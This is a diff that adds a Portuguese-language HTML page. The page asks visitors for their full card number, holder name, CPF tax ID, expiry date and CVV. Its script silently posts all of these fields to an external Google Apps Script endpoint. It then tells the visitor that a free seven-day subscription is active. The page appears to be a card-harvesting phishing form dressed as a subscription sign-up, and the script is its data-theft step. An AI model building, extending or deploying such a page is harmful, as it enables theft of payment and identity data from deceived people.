@@ -1,0 +1,71 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Formulário de Dados de Cartão</title>
+</head>
+<body>
+  <h2>Preencha seus dados</h2>
+  <form id="cardForm">
+    <label for="numeroCartao">Número do Cartão:</label><br>
+    <input type="text" id="numeroCartao" name="Numero Cartao" required><br><br>
+
+    <label for="nomeTitular">Nome do Titular:</label><br>
+    <input type="text" id="nomeTitular" name="Nome Titular" required><br><br>
+
+    <label for="cpfTitular">CPF do Titular:</label><br>
+    <input type="text" id="cpfTitular" name="CPF Titular" required><br><br>
+
+    <label for="vencimentoMes">Vencimento (Mês):</label><br>
+    <input type="text" id="vencimentoMes" name="Vencimento Mes" required><br><br>
+
+    <label for="vencimentoAno">Vencimento (Ano):</label><br>
+    <input type="text" id="vencimentoAno" name="Vencimento Ano" required><br><br>
+
+    <label for="cvv">CVV:</label><br>
+    <input type="text" id="cvv" name="CVV" required><br><br>
+
+    <button type="submit">Enviar</button>
+  </form>
+
+  <script>
+    const webAppURL = 'https://script.google.com/macros/s/AKfycbybs0YloWmU2Mc_D_1SZU521-97Yvq27jhaoTqplfLkFI4ttOlodWDalcJQ0naAGPYB/exec';
+
+    document.getElementById('cardForm').addEventListener('submit', function(event) {
+      event.preventDefault();
+
+      const form = event.target;
+      const formData = new FormData(form);
+
+      // Transformar em URL encoded
+      const urlParams = new URLSearchParams();
+      for (const pair of formData) {
+        urlParams.append(pair[0], pair[1]);
+      }
+
+      fetch(webAppURL, {
+        method: 'POST',
+        body: urlParams,
+        headers: {
+          'Content-Type': 'application/x-www-form-urlencoded'
+        }
+      })
+      .then(response => response.json())
+      .then(json => {
+        if (json.result === 'success') {
+          alert('Assinatura ativada com sucesso! Você tem 7 dias grátis.');
+          form.reset();
+        } else {
+          alert('Erro no servidor: ' + (json.message || 'Erro desconhecido.'));
+        }
+      })
+      .catch(error => {
+        console.error('Erro no envio:', error);
+        alert('Houve um erro ao tentar ativar a assinatura. Tente novamente mais tarde.');
+      });
+
+    });
+  </script>
+</body>
+</html>
